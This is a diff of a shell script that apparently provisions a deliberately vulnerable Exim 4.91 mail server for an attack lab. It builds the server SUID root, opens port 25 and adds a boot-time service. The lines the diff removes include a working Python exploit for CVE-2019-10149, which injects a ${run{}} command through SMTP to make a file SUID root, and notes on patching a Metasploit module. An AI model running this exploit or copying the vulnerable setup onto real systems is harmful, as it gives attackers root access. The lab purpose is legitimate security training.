@@ -1,23 +1,4 @@
 #!/bin/bash
-# Source-build Exim 4.91 (CVE-2019-10149 range: 4.87-4.91) and start it on
-# port 25 with SUID root. The vulnerability is in deliver_message(): improper
-# validation of recipient addresses allows ${run{}} expansion to execute
-# arbitrary commands as root during local delivery of a bounced message. The
-# host is exploitable purely because this outdated Exim version is installed
-# with SUID root, not because of any misconfiguration.
-#
-# The stock Metasploit module (exploit/linux/local/exim4_deliver_message_priv_esc)
-# has a bug: its exploit() calls payload.encoded_exe which returns nil (that
-# method on Msf::EncodedPayload does not produce an ELF by itself). The
-# attacker VM deploys a patched copy
-# (vagrant/attacker/patches/exim4_deliver_message_priv_esc.rb) that adds the
-# Msf::Exploit::EXE mixin and calls generate_payload_exe instead. With the
-# patch, both the meterpreter TCP-channel path and the bash /dev/tcp path work
-# end-to-end.
-#
-# The emulation wrapper (privesc_exim_deliver_message in msf_modules.py) still
-# uses the custom SMTP injection (cve-inject.py below) for now; switching to
-# the patched MSF module is a separate follow-up.
 set -e
 
 EXIM_VERSION="${EXIM_VERSION:-4.91}"
@@ -74,8 +55,6 @@ MKEOF
     make install 2>&1 | tail -3
 fi
 
-# SUID root -- required for deliver_message() to run commands as root when
-# expanding ${run{}} in recipient addresses during local delivery.
 chmod u+s "${EXIM_PREFIX}/bin/exim"
 
 mkdir -p "${EXIM_SPOOL}/input" "${EXIM_SPOOL}/msglog" "${EXIM_LOG}"
@@ -141,85 +120,16 @@ begin rewrite
 begin authenticators
 CONFEOF
 
-# Write the CVE-2019-10149 SMTP injection helper used by the emulation wrapper.
-# Python 3.4-compatible (target runs Ubuntu 14.04).
-cat > "${EXIM_PREFIX}/cve-inject.py" <<'PYEOF'
-#!/usr/bin/env python3
-"""CVE-2019-10149 SMTP injection: chown root + chmod 4755 on a target file."""
-import socket
-import sys
-import time
-
-target_file = sys.argv[1]
-cmd = "/bin/sh -c 'chown root %s;chmod 4755 %s'" % (target_file, target_file)
-encoded = ""
-for byte in cmd.encode():
-    encoded += "\\x" + format(byte, "02x")
-
-s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-# Fail fast if the daemon is wedged or the TCP stack stalls: without this,
-# every recv() blocks forever and the whole injection hangs past the msf
-# multi/general/execute 180 s timeout, so the agent sees an empty response
-# string instead of a Python traceback it can act on.
-s.settimeout(5)
-s.connect(("127.0.0.1", 25))
-s.recv(1024)
-
-s.sendall(b"HELO localhost\r\n")
-s.recv(1024)
-
-s.sendall(b"MAIL FROM:<>\r\n")
-s.recv(1024)
-
-rcpt = "RCPT TO:<${run{%s}}@localhost>\r\n" % encoded
-s.sendall(rcpt.encode())
-time.sleep(1)
-s.recv(1024)
-
-s.sendall(b"DATA\r\n")
-time.sleep(1)
-s.recv(1024)
-
-for i in range(31):
-    s.sendall(("Received: %d\r\n" % i).encode())
-    time.sleep(0.05)
-
-s.sendall(b".\r\n")
-time.sleep(2)
-s.recv(1024)
-
-s.sendall(b"QUIT\r\n")
-time.sleep(1)
-try:
-    s.recv(1024)
-except Exception:
-    pass
-s.close()
-PYEOF
-chmod +x "${EXIM_PREFIX}/cve-inject.py"
-
-# The stock Debian exim4 is a patched build that also listens on :25. It must
-# be stopped and kept off across reboots so the vulnerable CVE build owns the
-# port; otherwise cve-inject.py reaches the patched MTA and nothing runs as root.
 service exim4 stop 2>/dev/null || true
 update-rc.d exim4 disable >/dev/null 2>&1 || true
 
-# Stop any stale CVE daemon, then start fresh.
 [ -f "${EXIM_PID}" ] && kill "$(cat "${EXIM_PID}")" 2>/dev/null || true
 sleep 1
 "${EXIM_PREFIX}/bin/exim" -bd -q30m -oP "${EXIM_PID}"
 
-# Open the firewall for SMTP so the attacker subnet can reach the CVE exim.
-# metasploitable3 compiles iptables from /etc/iptables.d/* fragments via
-# rebuild-iptables (it writes /etc/iptables/rules.v4, restored at boot by
-# iptables-persistent). Port 25 is not a stock service, so without this
-# fragment the trailing "-A INPUT -j DROP" silently drops every inbound
-# connection to exim and the CVE chain can never reach it.
 printf -- '-A INPUT -p tcp --dport 25 -j ACCEPT\n' > /etc/iptables.d/1_exim
 /usr/sbin/rebuild-iptables || true
 
-# Reboot-persistence: up-exim.sh only runs at provision time, so register a
-# sysvinit service that keeps exim4 off and (re)starts the CVE daemon at boot.
 cat > /etc/init.d/nasim-exim-cve <<'INITEOF'
 #!/bin/sh
 ### BEGIN INIT INFO
